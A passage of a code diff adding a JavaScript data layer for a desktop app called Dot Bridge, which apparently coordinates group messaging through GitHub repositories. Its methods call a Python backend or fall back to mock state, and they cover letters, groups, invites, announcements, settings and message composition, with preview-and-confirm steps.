+        handoff_target: { id: mockState.handoff, label: findLabel(mockState.handoff_options, mockState.handoff) },
+        me: mockState.me,
+        letters: pendingLetters.map(function (p) {
+          return {
+            key: p.queue_key,
+            sender: p.sender,
+            title: p.title,
+            type: "提问",
+            time: "",
+            format_error: null,
+            translated_title: null
+          };
+        }),
+        current: letter ? letter.key : null,
+        letter: letter,
+        warnings: clone(mockState.warnings || []),
+        busy: false
+      }));
+    },
+
+    getChange: function (group, sha, path) {
+      if (isPywebviewPresent()) {
+        return callApi("get_change", [group, sha, path]);
+      }
+      var key = group + "/" + sha + "/" + path;
+      var found = mockState.mockChanges && mockState.mockChanges[key];
+      if (!found) {
+        return Promise.resolve({
+          ok: false,
+          error: "无法读取该路径的 diff",
+          diff_note: "无法读取该路径的 diff"
+        });
+      }
+      return Promise.resolve(clone(found));
+    },
+
+    ack: function (group, sha, paths) {
+      if (isPywebviewPresent()) {
+        return callApi("ack", [group, sha, paths]);
+      }
+      var before = (mockState.warnings || []).length;
+      mockState.warnings = (mockState.warnings || []).filter(function (w) {
+        var shown = (w.files || []).map(function (f) { return f.path; });
+        return !(w.group === group && w.sha === sha && JSON.stringify(shown) === JSON.stringify(paths));
+      });
+      if (mockState.warnings.length === before) {
+        return Promise.resolve({ ok: false, error: "该告警已过期或已确认" });
+      }
+      syncMockCounts();
+      return Promise.resolve({ ok: true });
+    },
+
+    select: function (queueKey) {
+      if (isPywebviewPresent()) {
+        return callApi("select", [queueKey]);
+      }
+      mockState.selected_queue_key = queueKey;
+      return Promise.resolve({ ok: true });
+    },
+
+    retryOutbox: function (id) { return callApi("client_retry_outbox", [id]); },
+    discardOutbox: function (id) { return callApi("client_discard_outbox", [id]); },
+    outboxDraft: function (id) { return callApi("client_outbox_draft", [id]); },
+
+    markSeen: function (group, filename, blob) {
+      if (isPywebviewPresent()) {
+        return callApi("client_mark_seen", [group, filename, blob || null]);
+      }
+      var messages = mockState.messagesByGroup[group] || [];
+      var msg = messages.find(function (m) { return m.folder === "inbox" && m.filename === filename; });
+      if (!msg) return Promise.resolve({ ok: false, error: "找不到收件箱信件" });
+      msg.is_new = false;
+      return Promise.resolve({ ok: true });
+    },
+
+    markShown: function (group, filename, commit) {
+      if (isPywebviewPresent()) {
+        return callApi("client_mark_shown", [group, filename, commit]);
+      }
+      return Promise.resolve({ ok: true });
+    },
+
+    clientMarkRead: function (group, filename, blob) {
+      if (isPywebviewPresent()) {
+        return callApi("client_mark_read", [group, filename, blob || null]);
+      }
+      var messages = mockState.messagesByGroup[group] || [];
+      var msg = messages.find(function (m) { return m.folder === "inbox" && m.filename === filename; });
+      if (!msg || !msg.unread) return Promise.resolve({ ok: false, error: "找不到未读信件" });
+      msg.pending = false;
+      msg.unread = false;
+      msg.read_by_me = true;
+      if (msg.read_by.indexOf(mockState.me) === -1) msg.read_by.push(mockState.me);
+      syncMockCounts();
+      return Promise.resolve({ ok: true });
+    },
+
+    markRead: function (queueKey) {
+      if (isPywebviewPresent()) {
+        if (!queueKey) {
+          return Promise.resolve({ ok: false, error: "当前消息缺少待审标识" });
+        }
+        return callApi("mark_read", [queueKey]);
+      }
+      var msg = findMockMessageByQueueKey(queueKey);
+      if (!msg) return Promise.resolve({ ok: false, error: "找不到待审信件" });
+      if (msg.mock_fail_read_error) {
+        return Promise.resolve({ ok: false, error: msg.mock_fail_read_error });
+      }
+      return DotBridgeData.clientMarkRead(msg.group, msg.filename).then(function (result) {
+        return result.ok ? { ok: true, message: "已标记为已读并推送" } : result;
+      });
+    },
+
+    handoff: function (queueKey) {
+      if (isPywebviewPresent()) {
+        if (!queueKey) {
+          return Promise.resolve({ ok: false, error: "当前消息缺少待审标识" });
+        }
+        return callApi("handoff", [queueKey]);
+      }
+      var msg = findMockMessageByQueueKey(queueKey);
+      if (!msg || !msg.pending) {
+        return Promise.resolve({ ok: false, error: "找不到待审信件" });
+      }
+      if (msg.mock_fail_handoff_error) {
+        return Promise.resolve({ ok: false, error: msg.mock_fail_handoff_error });
+      }
+      msg.handed_off = true;
+      msg.pending = false;
+      syncMockCounts();
+      return Promise.resolve({ ok: true, message: "已生成交接单" });
+    },
+
+    markReadMany: function (keys) {
+      if (isPywebviewPresent()) {
+        return callApi("mark_read_many", [keys]);
+      }
+      return runMockBatch(keys, "markRead");
+    },
+
+    handoffMany: function (keys) {
+      if (isPywebviewPresent()) {
+        return callApi("handoff_many", [keys]);
+      }
+      return runMockBatch(keys, "handoff");
+    },
+
+    ignore: function (queueKey) {
+      if (isPywebviewPresent()) {
+        if (!queueKey) {
+          return Promise.resolve({ ok: false, error: "当前消息缺少待审标识" });
+        }
+        return callApi("ignore", [queueKey]);
+      }
+      var msg = findMockMessageByQueueKey(queueKey);
+      if (msg) {
+        msg.pending = false;
+      }
+      syncMockCounts();
+      return Promise.resolve({ ok: true });
+    },
+
+    openLetter: function (queueKey) {
+      if (isPywebviewPresent()) {
+        if (!queueKey) {
+          return Promise.resolve({ ok: false, error: "当前消息缺少待审标识" });
+        }
+        return callApi("open_letter", [queueKey]);
+      }
+      return Promise.resolve({ ok: true });
+    },
+
+    getSettings: function (group) {
+      if (isPywebviewPresent()) {
+        return callApi("get_settings", group ? [group] : []);
+      }
+      return Promise.resolve(clone({
+        backend: mockState.backend,
+        options: mockState.options,
+        language: mockState.language,
+        tray_enabled: mockState.tray_enabled,
+        hotkey: mockState.hotkey,
+        remarks: mockState.remarks[group || mockState.active_group] || {},
+        reminder_mode: mockState.reminder_mode,
+        handoff: mockState.handoff,
+        handoff_saved: true,
+        handoff_options: mockState.handoff_options,
+        languages: mockState.languages
+      }));
+    },
+
+    clientTheme: function () {
+      if (isPywebviewPresent()) {
+        return callApi("client_theme", []);
+      }
+      return Promise.resolve(mockState.theme);
+    },
+
+    setTheme: function (id) {
+      var next = VALID_THEMES.indexOf(id) !== -1 ? id : "light";
+      if (isPywebviewPresent()) {
+        return callApi("set_theme", [next]);
+      }
+      mockState.theme = next;
+      writeStorage(THEME_KEY, next);
+      return Promise.resolve({ ok: true });
+    },
+
+    setReminderMode: function (mode, group) {
+      var hasGroup = typeof group === "string" && Boolean(group);
+      var allowed = hasGroup ? VALID_REMINDER_MODES.concat(["follow"]) : VALID_REMINDER_MODES;
+      if (allowed.indexOf(mode) === -1) {
+        return Promise.resolve({ ok: false, error: "无效的提醒模式" });
+      }
+      if (isPywebviewPresent()) {
+        return callApi("set_reminder_mode", hasGroup ? [mode, group] : [mode]);
+      }
+      if (hasGroup) {
+        var groupObj = findMockGroup(group);
+        if (!groupObj) {
+          return Promise.resolve({ ok: false, error: "群组不存在" });
+        }
+        if (mode === "follow") {
+          groupObj.reminder_follow = true;
+          groupObj.reminder_mode = mockState.reminder_mode;
+          return Promise.resolve({
+            ok: true,
+            reminder_mode: mockState.reminder_mode,
+            group: groupObj.group,
+            follow: true
+          });
+        }
+        groupObj.reminder_follow = false;
+        groupObj.reminder_mode = mode;
+        return Promise.resolve({
+          ok: true,
+          reminder_mode: mode,
+          group: groupObj.group,
+          follow: false
+        });
+      }
+      mockState.reminder_mode = mode;
+      writeStorage(REMINDER_KEY, mode);
+      syncMockCounts();
+      return Promise.resolve({ ok: true, reminder_mode: mode, group: null, follow: false });
+    },
+
+    setGroupLabel: function (group, label) {
+      var cleanLabel = typeof label === "string" ? label.trim() : "";
+      if (!group || !cleanLabel) {
+        return Promise.resolve({ ok: false, error: "显示名不能为空" });
+      }
+      if (isPywebviewPresent()) {
+        return callApi("set_group_label", [group, cleanLabel]);
+      }
+      var groupObj = findMockGroup(group);
+      if (!groupObj) {
+        return Promise.resolve({ ok: false, error: "群组不存在" });
+      }
+      groupObj.label = cleanLabel;
+      (mockState.starred || []).forEach(function (s) {
+        if (s && s.group === groupObj.group) s.label = cleanLabel;
+      });
+      (mockState.warnings || []).forEach(function (w) {
+        if (w && w.group === groupObj.group) w.label = cleanLabel;
+      });
+      return Promise.resolve({ ok: true, group: groupObj.group, label: cleanLabel });
+    },
+
+    addGroupCheck: function (link) {
+      if (isPywebviewPresent()) {
+        return callApi("client_add_group_check", [link]);
+      }
+      var slug = parseMockRepoLink(link);
+      if (!slug) {
+        return Promise.resolve({ ok: false, error: "请输入 GitHub HTTPS 链接、SSH 链接或 owner/name" });
+      }
+      var existing = findMockGroupCasefold(slug);
+      if (existing) {
+        return Promise.resolve({
+          ok: true,
+          key: existing.group,
+          status: "已添加",
+          reason: "",
+          path: "/demo/moonfen/groups/existing/repo",
+          workdir: null
+        });
+      }
+      var low = slug.toLowerCase();
+      if (low.indexOf("missing") !== -1 || low.indexOf("404") !== -1 || low.indexOf("fail") !== -1) {
+        return Promise.resolve({ ok: false, error: "无法读取 GitHub 仓库，请检查仓库是否存在及读取权限" });
+      }
+      if (low.indexOf("nobridge") !== -1 || low.indexOf("new") !== -1 || low.indexOf("empty") !== -1) {
+        return Promise.resolve({ ok: false, error: "该仓库还没有桥，请使用 create-bridge 建桥" });
+      }
+      if (low.indexOf("nomember") !== -1 || low.indexOf("denied") !== -1) {
+        return Promise.resolve({ ok: false, error: "请群里现有成员把你加进成员名单" });
+      }
+      if (low.indexOf("readonly") !== -1 || low.indexOf("-ro") !== -1 || low.indexOf("/ro") !== -1) {
+        return Promise.resolve({
+          ok: true,
+          key: slug,
+          status: "只读加入",
+          reason: "没有推送权限",
+          path: "/demo/moonfen/groups/mock-ro/repo",
+          workdir: null,
+          me: mockState.me,
+          branch: "main",
+          scope: "bridge"
+        });
+      }
+      return Promise.resolve({
+        ok: true,
+        key: slug,
+        status: "将加入",
+        reason: "",
+        path: "/demo/moonfen/groups/mock-new/repo",
+        workdir: null,
+        me: mockState.me,
+        branch: "main",
+        scope: "bridge"
+      });
+    },
+
+    addGroup: function (link, workdir, confirm) {
+      var cleanWorkdir = (typeof workdir === "string" && workdir.trim()) ? workdir.trim() : null;
+      var flag = confirm === true;
+      if (isPywebviewPresent()) {
+        return callApi("client_add_group", [link, cleanWorkdir, flag]);
+      }
+      if (!flag) {
+        return Promise.resolve({ ok: false, error: "加入群组需要二次确认" });
+      }
+      return DotBridgeData.addGroupCheck(link).then(function (check) {
+        if (!check || check.ok === false) {
+          return check || { ok: false, error: "检查仓库失败" };
+        }
+        if (check.status === "已添加") {
+          return check;
+        }
+        if (cleanWorkdir && /bad|invalid|wrong/i.test(cleanWorkdir)) {
+          return { ok: false, error: "工作目录的 origin 与群组不符" };
+        }
+        var isReadonly = check.status === "只读加入";
+        var key = check.key;
+        var label = key.split("/")[1] || key;
+        var nowIso = new Date().toISOString();
+        mockState.groups.unshift({
+          group: key,
+          label: label,
+          me: mockState.me,
+          unread: 0,
+          new: 0,
+          pending: 0,
+          scanned_at: Math.floor(Date.now() / 1000),
+          not_scanned: false,
+          last_activity: nowIso,
+          scope: "bridge",
+          reminder_mode: mockState.reminder_mode,
+          reminder_follow: true,
+          readonly: isReadonly,
+          readonly_reason: isReadonly ? (check.reason || "没有推送权限") : null,
+          error: null,
+          members: [mockState.me, "reedfox"],
+          platforms: { mistfin: "Windows", reedfox: "Mac" }
+        });
+        mockState.messagesByGroup[key] = [];
+        syncMockCounts();
+        return {
+          ok: true,
+          key: key,
+          status: isReadonly ? "只读加入" : "已加入",
+          reason: check.reason || "",
+          path: check.path,
+          workdir: cleanWorkdir
+        };
+      });
+    },
+
+    createBridgePreview: function (link, platform, agentsLine) {
+      var plat = (typeof platform === "string" && platform.trim()) ? platform.trim() : "Windows";
+      var withAgents = Boolean(agentsLine);
+      if (isPywebviewPresent()) {
+        return callApi("client_create_bridge_preview", [link, plat, withAgents]);
+      }
+      var slug = parseMockRepoLink(link);
+      if (!slug) {
+        return Promise.resolve({ ok: false, error: "请输入 GitHub HTTPS 链接、SSH 链接或 owner/name" });
+      }
+      if (findMockGroupCasefold(slug)) {
+        return Promise.resolve({ ok: false, error: "群组已添加" });
+      }
+      if (/readonly|nopush/i.test(slug)) {
+        return Promise.resolve({ ok: false, error: "没有推送权限" });
+      }
+      var me = mockState.me || "mistfin";
+      var files = {
+        ".bridge/PROTOCOL.md": "# 月沼观测站（演示）\n\n只读 Dot Bridge 已审的观测记录。请在 Dot Bridge 中预览回复，用户确认后再发送。\n",
+        ".bridge/TEMPLATE.md": "---\nfrom: mistfin\nto: reedfox\nmention: 是\ntype: 提问\nreply_to:\n---\n## 一句话摘要\n请核对北岸水位。\n\n## 问题\n水尺读数是多少？\n\n## 已读确认\n- [ ] reedfox\n",
+        ".bridge/contracts.md": buildMockContracts([me], (function () { var p = {}; p[me] = plat; return p; })()),
+        ".bridge/README.md": "# 群聊桥\n\n本目录由 Dot Bridge 自动初始化，具体规则见 `.bridge/PROTOCOL.md`。\n",
+        ".bridge/VERSION": "1\n",
+        ".bridge/inbox/.gitkeep": "",
+        ".bridge/archive/.gitkeep": "",
+        ".bridge/status/.gitkeep": ""
+      };
+      if (withAgents) {
+        files["AGENTS.md"] = "# 项目协作指南\n\n记录水位时请注明观测点和单位。\n\n本仓库的 AI 群聊见 .bridge/PROTOCOL.md，按其中规则办。\n";
+      }
+      var previewHash = mockHexHash("bridge:" + slug + ":" + plat + ":" + String(withAgents));
+      var receipt = {
+        key: slug,
+        branch: "main",
+        base: "392ee7107af997bd074715564c16d01296f29eae",
+        me: me,
+        platform: plat,
+        agents_line: withAgents,
+        workdir: null,
+        files: files,
+        preview_hash: previewHash
+      };
+      mockState.bridgePreviews[slug.toLowerCase()] = clone(receipt);
+      return Promise.resolve(Object.assign({ ok: true }, clone(receipt)));
+    },
+
+    createBridgeConfirm: function (link, previewHash, confirm, workdir) {
+      var cleanWorkdir = (typeof workdir === "string" && workdir.trim()) ? workdir.trim() : null;
+      var flag = confirm === true;
+      if (isPywebviewPresent()) {
+        return callApi("client_create_bridge_confirm", [link, previewHash, flag, cleanWorkdir]);
+      }
+      if (!flag || typeof previewHash !== "string" || !previewHash) {
+        return Promise.resolve({ ok: false, error: "请先确认建桥预览" });
+      }
+      var slug = parseMockRepoLink(link);
+      if (!slug) {
+        return Promise.resolve({ ok: false, error: "群组链接无效" });
+      }
+      var saved = mockState.bridgePreviews[slug.toLowerCase()];
+      if (!saved || saved.preview_hash !== previewHash) {
+        return Promise.resolve({ ok: false, error: "预览哈希不符，请重新预览" });
+      }
+      if (cleanWorkdir && /bad|invalid|wrong/i.test(cleanWorkdir)) {
+        return Promise.resolve({ ok: false, error: "工作目录的 origin 与群组不符" });
+      }
+      if (/pushfail/i.test(slug)) {
+        return Promise.resolve({ ok: false, error: "推送失败，远端分支已有新提交，请重新预览后重试" });
+      }
+      var key = saved.key;
+      var label = key.split("/")[1] || key;
+      var nowIso = new Date().toISOString();
+      var platforms = {};
+      platforms[saved.me] = saved.platform || "Windows";
+      mockState.groups.unshift({
+        group: key,
+        label: label,
+        me: saved.me,
+        unread: 0,
+        new: 0,
+        pending: 0,
+        scanned_at: Math.floor(Date.now() / 1000),
+        not_scanned: false,
+        last_activity: nowIso,
+        scope: "bridge",
+        reminder_mode: mockState.reminder_mode,
+        reminder_follow: true,
+        readonly: false,
+        readonly_reason: null,
+        error: null,
+        members: [saved.me],
+        platforms: platforms
+      });
+      mockState.messagesByGroup[key] = [];
+      delete mockState.bridgePreviews[slug.toLowerCase()];
+      syncMockCounts();
+      return Promise.resolve({
+        ok: true,
+        key: key,
+        status: "已建桥",
+        sha: "53fd53bd14c31afdd7aa5f605bdc9f22c7ea669e"
+      });
+    },
+
+    invitePreview: function (key, login) {
+      var cleanLogin = typeof login === "string" ? login.trim() : "";
+      if (isPywebviewPresent()) {
+        return callApi("client_invite_preview", [key, cleanLogin]);
+      }
+      if (!cleanLogin || !/^[A-Za-z0-9](?:[A-Za-z0-9-]{0,38})$/.test(cleanLogin)) {
+        return Promise.resolve({ ok: false, error: "无效的 GitHub 用户名" });
+      }
+      var groupObj = findMockGroup(key);
+      if (!groupObj) {
+        return Promise.resolve({ ok: false, error: "群组未添加" });
+      }
+      if (groupObj.readonly) {
+        return Promise.resolve({ ok: false, error: "该群为只读，无法邀请成员" });
+      }
+      if (cleanLogin.toLowerCase() === "notfound") {
+        return Promise.resolve({ ok: false, error: "未找到该 GitHub 用户" });
+      }
+      var already = (groupObj.members || []).some(function (m) {
+        return String(m).toLowerCase() === cleanLogin.toLowerCase();
+      });
+      if (already) {
+        return Promise.resolve({ ok: false, error: "该成员已在成员名单中" });
+      }
+      var ownerType = groupObj.group.indexOf("demo/") === 0 ? "User" : "Organization";
+      var inviteNote = ownerType === "Organization"
+        ? ("给 " + cleanLogin + " 发只读仓库邀请；接受后自动 @ 他并附安装链接；装好 Dot Bridge 加入后自动升为写权限。")
+        : ("个人仓库在 GitHub 上只能给写权限，对方接受后直接能写。接受后自动 @ " + cleanLogin + " 并附安装链接。");
+      var comment = "@" + cleanLogin + " 你已加入群聊仓库 " + groupObj.group + "。请安装 Dot Bridge：（安装链接）" +
+        "\n装好后在侧边栏“＋ 添加群组”粘贴本仓库链接加入。";
+      if (ownerType === "Organization") comment += "加入后会自动获得写权限。";
+      var previewHash = mockHexHash("invite:" + groupObj.group + ":" + cleanLogin + ":" + ownerType + ":" + inviteNote + ":" + comment);
+      var receipt = {
+        key: groupObj.group,
+        branch: "main",
+        base: "25de488e57b7b2269efdde77c5745007014964ce",
+        login: cleanLogin,
+        owner_type: ownerType,
+        github_invite_note: inviteNote,
+        github_invite_comment: comment,
+        files: {},
+        preview_hash: previewHash
+      };
+      mockState.invitePreviews[groupObj.group] = clone(receipt);
+      return Promise.resolve(Object.assign({ ok: true }, clone(receipt)));
+    },
+
+    inviteConfirm: function (key, login, previewHash, confirm) {
+      var flag = confirm === true;
+      if (isPywebviewPresent()) {
+        return callApi("client_invite_confirm", [key, login, previewHash, flag]);
+      }
+      if (!flag || typeof previewHash !== "string" || !previewHash) {
+        return Promise.resolve({ ok: false, error: "请先确认邀请预览" });
+      }
+      var groupObj = findMockGroup(key);
+      if (!groupObj) {
+        return Promise.resolve({ ok: false, error: "群组未添加" });
+      }
+      var saved = mockState.invitePreviews[groupObj.group];
+      if (!saved || saved.preview_hash !== previewHash || saved.login !== login) {
+        return Promise.resolve({ ok: false, error: "预览哈希不符，请重新预览" });
+      }
+      if (String(login || "").toLowerCase() === "pushfail") {
+        return Promise.resolve({ ok: false, error: "发送仓库邀请失败，请检查管理员权限后重试" });
+      }
+      delete mockState.invitePreviews[groupObj.group];
+      return Promise.resolve({
+        ok: true,
+        key: groupObj.group,
+        status: "已邀请",
+        github_invite: "sent",
+        sha: null
+      });
+    },
+
+    leaveGroupPreview: function (key) {
+      if (isPywebviewPresent()) {
+        return callApi("client_leave_group_preview", [key]);
+      }
+      var groupObj = findMockGroup(key);
+      if (!groupObj) {
+        return Promise.resolve({ ok: false, error: "群组不存在" });
+      }
+      var localOnly = Boolean(groupObj.readonly);
+      var desc = localOnly
+        ? "只读群无法通知其他成员，只会从本机移除。你的工作目录和 GitHub 权限不受影响。"
+        : "退出后将在成员名单中标记为已退出，其他成员的 Dot Bridge 会收到退群通知，并清理本机该群数据。你的工作目录和 GitHub 权限不受影响。";
+      var previewHash = mockHexHash("leave:" + groupObj.group + ":" + String(localOnly) + ":" + desc);
+      var receipt = {
+        key: groupObj.group,
+        description: desc,
+        local_only: localOnly,
+        preview_hash: previewHash
+      };
+      mockState.leavePreviews[groupObj.group] = clone(receipt);
+      return Promise.resolve(Object.assign({ ok: true }, clone(receipt)));
+    },
+
+    leaveGroupConfirm: function (key, previewHash, confirm) {
+      var flag = confirm === true;
+      if (isPywebviewPresent()) {
+        return callApi("client_leave_group_confirm", [key, previewHash, flag]);
+      }
+      if (!flag || typeof previewHash !== "string" || !previewHash) {
+        return Promise.resolve({ ok: false, error: "请先确认退出群预览" });
+      }
+      var saved = mockState.leavePreviews[key];
+      if (!saved || saved.preview_hash !== previewHash) {
+        return Promise.resolve({ ok: false, error: "预览哈希不符，请重新操作" });
+      }
+      var before = mockState.groups.length;
+      mockState.groups = mockState.groups.filter(function (g) {
+        return g && g.group !== key;
+      });
+      if (mockState.groups.length === before) {
+        return Promise.resolve({ ok: false, error: "群组不存在" });
+      }
+      delete mockState.leavePreviews[key];
+      delete mockState.messagesByGroup[key];
+      mockState.warnings = (mockState.warnings || []).filter(function (w) {
+        return w && w.group !== key;
+      });
+      mockState.starred = (mockState.starred || []).filter(function (s) {
+        return s && s.group !== key;
+      });
+      if (mockState.active_group === key) {
+        mockState.active_group = (mockState.groups[0] && mockState.groups[0].group) || null;
+        mockState.active_focus = null;
+        if (!mockState.active_group) {
+          mockState.chat_open = false;
+        }
+      }
+      syncMockCounts();
+      return Promise.resolve({
+        ok: true,
+        key: key,
+        status: "已退出",
+        local_only: Boolean(saved.local_only)
+      });
+    },
+
+    notices: function () {
+      if (isPywebviewPresent()) {
+        return callApi("client_notices", []);
+      }
+      var cutoff = Math.floor(Date.now() / 1000) - 30 * 86400;
+      var recent = (mockState.noticesAll || []).filter(function (n) {
+        return n && typeof n.at === "number" && n.at >= cutoff;
+      });
+      var unread = recent.filter(function (n) { return !n.read; }).length;
+      return Promise.resolve(clone({
+        ok: true,
+        unread: unread,
+        notices: recent
+      }));
+    },
+
+    markNoticesRead: function () {
+      if (isPywebviewPresent()) {
+        return callApi("client_mark_notices_read", []);
+      }
+      (mockState.noticesAll || []).forEach(function (n) {
+        if (n) n.read = true;
+      });
+      return Promise.resolve({ ok: true });
+    },
+
+    noticeHistory: function (offset, limit) {
+      var safeOffset = typeof offset === "number" && offset >= 0 ? Math.floor(offset) : 0;
+      var safeLimit = typeof limit === "number" && limit > 0 ? Math.floor(limit) : 50;
+      if (isPywebviewPresent()) {
+        return callApi("client_notice_history", [safeOffset, safeLimit]);
+      }
+      var all = mockState.noticesAll || [];
+      return Promise.resolve(clone({
+        ok: true,
+        total: all.length,
+        notices: all.slice(safeOffset, safeOffset + safeLimit)
+      }));
+    },
+
+    adminGroups: function (refresh) {
+      var flag = Boolean(refresh);
+      if (isPywebviewPresent()) {
+        return callApi("admin_groups", [flag]);
+      }
+      var specs = [
+        { group: "moonfen/field-notes", fallbackLabel: "月沼观测站", admin: true },
+        { group: "moonfen/trail-map", fallbackLabel: "栈道地图组", admin: true },
+        { group: "moonfen/sketchbook", fallbackLabel: "水鸟绘本组", admin: false }
+      ];
+      var groups = [];
+      specs.forEach(function (spec) {
+        var found = findMockGroup(spec.group);
+        if (found) {
+          groups.push({
+            group: found.group,
+            label: found.label || spec.fallbackLabel,
+            admin: spec.admin
+          });
+        }
+      });
+      return Promise.resolve(clone({
+        ok: true,
+        groups: groups
+      }));
+    },
+
+    announcePreview: function (groups, text) {
+      var groupList = Array.isArray(groups)
+        ? groups.filter(function (g) { return typeof g === "string" && g.trim(); })
+        : [];
+      var cleanText = typeof text === "string" ? text : "";
+      if (isPywebviewPresent()) {
+        return callApi("announce_preview", [groupList, cleanText]);
+      }
+      if (!groupList.length) {
+        return Promise.resolve({ ok: false, error: "请至少选择一个群组" });
+      }
+      if (!cleanText.trim()) {
+        return Promise.resolve({ ok: false, error: "公告内容不能为空" });
+      }
+      if (cleanText.length > 2000) {
+        return Promise.resolve({ ok: false, error: "公告内容不能超过 2000 字" });
+      }
+      var adminKeys = {
+        "moonfen/field-notes": true,
+        "moonfen/trail-map": true
+      };
+      var previewGroups = [];
+      var labelsByKey = {};
+      for (var i = 0; i < groupList.length; i += 1) {
+        var gKey = groupList[i];
+        var gObj = findMockGroup(gKey);
+        if (!gObj || !adminKeys[gKey]) {
+          return Promise.resolve({ ok: false, group: gKey, error: "没有该群组的管理员权限" });
+        }
+        var gLabel = gObj.label || gObj.group;
+        labelsByKey[gKey] = gLabel;
+        previewGroups.push({
+          group: gKey,
+          label: gLabel,
+          preview_hash: mockHexHash("announce:" + gKey + ":" + cleanText)
+        });
+      }
+      var overallHash = mockHexHash("announce:" + groupList.join(",") + ":" + cleanText);
+      mockState.announcePreviews[overallHash] = {
+        groups: groupList.slice(),
+        labels: labelsByKey,
+        text: cleanText,
+        preview_hash: overallHash,
+        sent: {}
+      };
+      return Promise.resolve(clone({
+        ok: true,
+        groups: previewGroups,
+        text: cleanText,
+        preview_hash: overallHash
+      }));
+    },
+
+    announceSend: function (groups, text, previewHash) {
+      var groupList = Array.isArray(groups)
+        ? groups.filter(function (g) { return typeof g === "string" && g.trim(); })
+        : [];
+      var cleanText = typeof text === "string" ? text : "";
+      var hash = typeof previewHash === "string" ? previewHash : "";
+      if (isPywebviewPresent()) {
+        return callApi("announce_send", [groupList, cleanText, hash]);
+      }
+      if (!groupList.length || !cleanText.trim() || !hash) {
+        return Promise.resolve({ ok: false, error: "参数不完整，请重新预览" });
+      }
+      var saved = mockState.announcePreviews[hash];
+      if (!saved || saved.text !== cleanText || JSON.stringify(saved.groups) !== JSON.stringify(groupList)) {
+        return Promise.resolve({ ok: false, error: "预览已变化，请重新预览" });
+      }
+      var nowSec = Math.floor(Date.now() / 1000);
+      var results = [];
+      groupList.forEach(function (gKey, idx) {
+        if (!saved.sent[gKey]) {
+          saved.sent[gKey] = true;
+          var gObj = findMockGroup(gKey);
+          var gLabel = (gObj && gObj.label) || (saved.labels && saved.labels[gKey]) || gKey;
+          mockState.noticesAll.unshift({
+            id: "notice-ann-" + Date.now() + "-" + idx,
+            key: gKey,
+            label: gLabel,
+            kind: "announcement",
+            title: "",
+            text: cleanText,
+            at: nowSec,
+            read: true,
+            sender: mockState.me || "mistfin"
+          });
+        }
+        results.push({ group: gKey, ok: true });
+      });
+      delete mockState.announcePreviews[hash];
+      return Promise.resolve(clone({
+        ok: true,
+        results: results
+      }));
+    },
+
+    setHotkey: function (hotkey) {
+      var parsed = parseHotkey(typeof hotkey === "string" ? hotkey : "");
+      if (!parsed.ok) {
+        return Promise.resolve({ ok: false, error: parsed.error });
+      }
+      if (isPywebviewPresent()) {
+        return callApi("set_hotkey", [parsed.canonical]);
+      }
+      mockState.hotkey = parsed.canonical;
+      writeStorage(HOTKEY_KEY, parsed.canonical);
+      return Promise.resolve({ ok: true, hotkey: parsed.canonical });
+    },
+
+    saveRemarks: function (remarks, group) {
+      var cleaned = {};
+      Object.keys(remarks || {}).forEach(function (k) {
+        var val = String(remarks[k] || "").trim().slice(0, 32);
+        cleaned[k] = val;
+      });
+      if (isPywebviewPresent()) {
+        return callApi("set_remarks", [cleaned, group]);
+      }
+      var stored = {};
+      Object.keys(cleaned).forEach(function (k) {
+        if (cleaned[k]) stored[k] = cleaned[k];
+      });
+      mockState.remarks[group] = clone(stored);
+      writeStorage(REMARKS_KEY, mockState.remarks);
+      return Promise.resolve({ ok: true, remarks: clone(stored) });
+    },
+
+    setTray: function (enabled) {
+      var flag = Boolean(enabled);
+      if (isPywebviewPresent()) {
+        return callApi("set_tray_enabled", [flag]);
+      }
+      mockState.tray_enabled = flag;
+      writeStorage(TRAY_KEY, flag);
+      return Promise.resolve({ ok: true });
+    },
+
+    setBackend: function (id) {
+      if (isPywebviewPresent()) {
+        return callApi("set_backend", [id]);
+      }
+      mockState.backend = id;
+      writeStorage(BACKEND_KEY, id);
+      return Promise.resolve({
+        ok: true,
+        message: "已切换到 " + findLabel(mockState.options, id) + "，之后的分析都用它"
+      });
+    },
+
+    setHandoff: function (id) {
+      if (isPywebviewPresent()) {
+        return callApi("set_handoff", [id]);
+      }
+      var valid = (mockState.handoff_options || []).some(function (opt) {
+        return opt && opt.id === id;
+      });
+      if (!valid || id === "file") {
+        return Promise.resolve({ ok: false, error: "参数无效" });
+      }
+      mockState.handoff = id;
+      writeStorage(HANDOFF_KEY, id);
+      return Promise.resolve({
+        ok: true,
+        message: "转到去处已切换为 " + findLabel(mockState.handoff_options, id)
+      });
+    },
+
+    setLanguage: function (id) {
+      if (isPywebviewPresent()) {
+        return callApi("set_language", [id]);
+      }
+      mockState.language = id;
+      writeStorage(LANG_KEY, id);
+      return Promise.resolve({
+        ok: true,
+        message: "已切换界面语言为 " + findLabel(mockState.languages, id)
+      });
+    },
+
+    scanNow: function () {
+      if (isPywebviewPresent()) {
+        return callApi("client_scan_now", []);
+      }
+      return Promise.resolve({ ok: true });
+    },
+
+    composePreview: function (group, recipients, letterType, subject, body, mention, replyTo) {
+      var toList = Array.isArray(recipients) ? recipients.slice() : [];
+      var cleanType = letterType || "提问";
+      var cleanSubject = typeof subject === "string" ? subject : "";
+      var cleanBody = typeof body === "string" ? body : "";
+      var cleanMention = Boolean(mention);
+      var cleanReplyTo = replyTo || null;
+      if (!toList.length) {
+        return Promise.resolve({ ok: false, error: "请至少选择一位收件人" });
+      }
+      if (!cleanBody.trim()) {
+        return Promise.resolve({ ok: false, error: "请输入消息正文" });
+      }
+      if (isPywebviewPresent()) {
+        return callApi("client_compose_preview", [
+          group,
+          toList,
+          cleanType,
+          cleanSubject,
+          cleanBody,
+          cleanMention,
+          cleanReplyTo
+        ]);
+      }
+      var previewLines = [
+        "---",
+        "from: " + mockState.me,
+        "to: " + toList.join(", "),
+        "mention: " + (cleanMention ? "是" : "否"),
+        "type: " + cleanType
+      ];
+      if (cleanReplyTo) {
+        previewLines.push("reply_to: " + cleanReplyTo);
+      }
+      previewLines.push("---", cleanBody);
+      return Promise.resolve({
+        ok: true,
+        filename: "mock-" + Date.now() + ".md",
+        text: previewLines.join("\n"),
+        sha256: mockHexHash(previewLines.join("\n")),
+        to: toList,
+        type: cleanType,
+        mention: cleanMention,
+        reply_to: cleanReplyTo,
+        warnings: [],
+        status_path: null,
+        status_line: null,
+        status_sha256: null
+      });
+    },
+
+    composeSend: function (
+      group,
+      recipients,
+      letterType,
+      subject,
+      body,
+      mention,
+      expectedFilename,
+      expectedSha256,
+      replyTo,
+      expectedStatusSha256,
+      replaceId
+    ) {
+      var toList = Array.isArray(recipients) ? recipients.slice() : [];
+      var cleanType = letterType || "提问";
